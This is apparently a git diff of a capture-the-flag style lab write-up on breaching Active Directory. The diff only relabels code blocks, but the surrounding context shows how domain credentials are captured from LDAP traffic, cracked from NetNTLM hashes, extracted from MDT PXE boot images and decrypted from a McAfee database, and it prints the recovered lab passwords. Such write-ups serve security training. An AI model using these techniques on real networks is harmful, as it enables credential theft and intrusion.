@@ -115,7 +115,7 @@ sudo tcpdump -SX -i breachad tcp port 389
 
 **Captured credential:**
 
-```
+```text
 svcLDAP : tryhackmeldappass1@
 ```
 
@@ -141,7 +141,7 @@ hashcat -m 5600 hash  --show
 
 **Recovered credential:**
 
-```
+```text
 svcFileCopy : FPassword1!
 ```
 
@@ -154,7 +154,7 @@ svcFileCopy : FPassword1!
 Large organisations use **Microsoft Deployment Toolkit (MDT)** with **PXE Boot** to deploy operating systems automatically over the network. When a new machine boots, it requests the install image via DHCP/TFTP. The security issue is that these images can contain domain credentials stored in plaintext inside `bootstrap.ini`, which MDT needs to authenticate against the deployment server during installation.
 
 **Attack flow:**
-```
+```text
 DHCP response → MDT server IP + BCD filename
   → TFTP download BCD file
     → parse BCD to find WIM image path
@@ -168,12 +168,12 @@ DHCP response → MDT server IP + BCD filename
 
 We access the PXE server URL to list available BCD files. These files store boot configuration for different hardware architectures.
 
-```
+```text
 http://pxeboot.za.tryhackme.com
 ```
 
 **Output:**
-```
+```text
 x64{2496BF6F-AC37-42F0-B0DB-F8B7417A6B6A}.bcd
 ```
 
@@ -225,7 +225,7 @@ Get-WimFile -bcdFile $BCDFile
 ```
 
 **Output:**
-```
+```text
 >> Parse the BCD file: conf.bcd
 >>>> Identify wim file : \Boot\x64\Images\LiteTouchPE_x64.wim
 \Boot\x64\Images\LiteTouchPE_x64.wim
@@ -256,7 +256,7 @@ Get-FindCredentials -WimFile pxeboot.wim
 ```
 
 **Output:**
-```
+```text
 >> Open pxeboot.wim
 >>>> Finding Bootstrap.ini
 >>>> >>>> DeployRoot = \\THMMDT\MTDBuildLab$
@@ -267,7 +267,7 @@ Get-FindCredentials -WimFile pxeboot.wim
 
 **Recovered credential:**
 
-```
+```text
 ZA\svcMDT : PXEBootSecure1@
 ```
 
@@ -280,7 +280,7 @@ ZA\svcMDT : PXEBootSecure1@
 **McAfee Enterprise Endpoint Security** (and other centrally deployed applications) need to authenticate against the domain during installation and operation. McAfee stores these credentials in a SQLite database called `ma.db`, located at a fixed system path. The password field is encrypted, but with a known key, which means it can be decrypted with a public tool. This technique applies to any centralised management application that stores credentials locally in configuration files.
 
 **Attack flow:**
-```
+```text
 Local access on breached host
   → copy ma.db via SCP
     → open with sqlitebrowser → table AGENT_REPOSITORIES
@@ -302,7 +302,7 @@ dir
 ```
 
 **Output:**
-```
+```text
 03/05/2022  10:03 AM       120,832 ma.db
 ```
 
@@ -347,14 +347,14 @@ python2 mcafee_sitelist_pwd_decrypt.py jWbTyS7BL1Hj7PkO5Di/QhhYmcGj5cOoZ2OkDTrFX
 ```
 
 **Output:**
-```
+```text
 Crypted password   : jWbTyS7BL1Hj7PkO5Di/QhhYmcGj5cOoZ2OkDTrFXsR/abAFPM9B3Q==
 Decrypted password : MyStrongPassword!
 ```
 
 **Recovered credential:**
 
-```
+```text
 ZA\svcAV : MyStrongPassword!
 ```
 
